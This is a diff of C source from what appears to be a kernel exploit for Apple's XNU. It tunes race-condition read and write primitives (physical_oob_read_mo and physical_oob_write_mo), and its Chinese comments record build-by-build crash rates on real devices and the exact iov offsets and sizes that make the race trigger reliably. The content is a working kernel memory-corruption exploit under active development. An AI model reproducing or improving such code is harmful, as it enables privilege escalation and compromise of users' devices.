@@ -150,21 +150,23 @@ kern_return_t physical_oob_read_mo(mach_port_t mo, mach_vm_offset_t mo_offset,
     atomic_store_explicit(&g_ctx.shared->target_object_offset_sync, mo_offset, memory_order_seq_cst);
 
     /*
-     * BUILD 59 —— iov 跟着 offset 一起移动，而不是拉长。
+     * BUILD 60 · STABLE BASELINE —— iov 回到 BUILD 55 的形态。
      *
-     * BUILD 58 的错：只改了 oob_offset，iov_base 仍固定在 pc_address+0x3f00、
-     * iov_len = offset + size。于是 offset 越大，写进文件缓存的字节越多：
-     *   offset 0x100  -> iov_len 0x1000（安全，11 次 0 崩）
-     *   offset 0x2e00 -> iov_len 0x3d00（≈ BUILD 56 的 0x4000，4 次 4 崩）
-     * 四次真机 4/4 黑屏，就是 75% 概率抽到「写量过大」的那三个 offset。
+     * 下面这四行是 11 次真机 0 崩的安全点，不要改：
+     *   iov_base = pc_address + 0x3f00  → 写文件时跨越 0x4000 这条 cluster 边界，
+     *                                     竞态就靠这条边界触发（BUILD 59 offset=0x100
+     *                                     把 base 挪到 0x4000 后，2001 页 0 次成功读）
+     *   iov_len  = offset + size        → 0x100 + 0xf00 = 0x1000
+     *   oob_offset = 0x100              → 固定
+     *   oob_size   = 0xf00              → 固定
      *
-     * 本版把 iov_base 和文件 offset 都 +offset，iov_len 固定为 size：
-     *   写量恒为 0xf00（等于 11 次 0 崩的 BUILD 55）
-     *   读的窗口位置仍按 offset 移动
-     * 边界：pc_address + 0x3f00 + 0x2e00 + 0xf00 = pc_address + 0x7c00 < 0x8000 ✓
+     * 已证明不可行的方向（详见 BUILD56~59 说明）：
+     *   oob_size 0x1700 -> 3/3 panic；0x3f00 -> 4/4 panic
+     *   oob_offset 轮换 + 拉长 iov -> 4/4 panic（写量随 offset 增长）
+     *   oob_offset 轮换 + 平移 iov -> 竞态失效（写不跨 cluster 边界）
      */
-    g_ctx.iov.iov_base = (void*)(g_ctx.pc_address + 0x3f00 + offset);
-    g_ctx.iov.iov_len = size;
+    g_ctx.iov.iov_base = (void*)(g_ctx.pc_address + 0x3f00);
+    g_ctx.iov.iov_len = offset + size;
 
     memcpy(buffer, &g_ctx.random_marker, sizeof(uint64_t));
     memcpy((void*)(g_ctx.pc_address + 0x3f00 + offset), &g_ctx.random_marker, sizeof(uint64_t));
@@ -177,7 +179,7 @@ kern_return_t physical_oob_read_mo(mach_port_t mo, mach_vm_offset_t mo_offset,
             break;
         }
         atomic_store_explicit(&g_ctx.shared->race_sync, 1, memory_order_seq_cst);
-        w = pwritev(g_ctx.read_fd, &g_ctx.iov, 1, 0x3f00 + offset);
+        w = pwritev(g_ctx.read_fd, &g_ctx.iov, 1, 0x3f00);
         /* 等 free_thread 把映射改掉；如果它死了，race_sync 不会归零，这里必须有超时 */
         int wait_spins = 0;
         while (atomic_load_explicit(&g_ctx.shared->race_sync, memory_order_seq_cst) == 1) {
@@ -291,9 +293,9 @@ kern_return_t physical_oob_write_mo(mach_port_t mo, mach_vm_offset_t mo_offset,
     atomic_store_explicit(&g_ctx.shared->target_object_sync, mo, memory_order_seq_cst);
     atomic_store_explicit(&g_ctx.shared->target_object_offset_sync, mo_offset, memory_order_seq_cst);
 
-    /* BUILD 59：与读原语一致，iov 跟着 offset 移动，写量恒为 size */
-    g_ctx.iov.iov_base = (void*)(g_ctx.pc_address + 0x3f00 + offset);
-    g_ctx.iov.iov_len = size;
+    /* BUILD 60 · STABLE：与读原语一致，回到 BUILD 55 的固定 iov 形态 */
+    g_ctx.iov.iov_base = (void*)(g_ctx.pc_address + 0x3f00);
+    g_ctx.iov.iov_len = offset + size;
     pwrite(g_ctx.write_fd, buffer, size, 0x3f00 + offset);
 
     int write_map_fails = 0;
@@ -312,7 +314,7 @@ kern_return_t physical_oob_write_mo(mach_port_t mo, mach_vm_offset_t mo_offset,
             return KERN_FAILURE;
         }
         atomic_store_explicit(&g_ctx.shared->race_sync, 1, memory_order_seq_cst);
-        preadv(g_ctx.write_fd, &g_ctx.iov, 1, 0x3f00 + offset);
+        preadv(g_ctx.write_fd, &g_ctx.iov, 1, 0x3f00);
 
         int wait_spins = 0;
         while (atomic_load_explicit(&g_ctx.shared->race_sync, memory_order_seq_cst) == 1) {
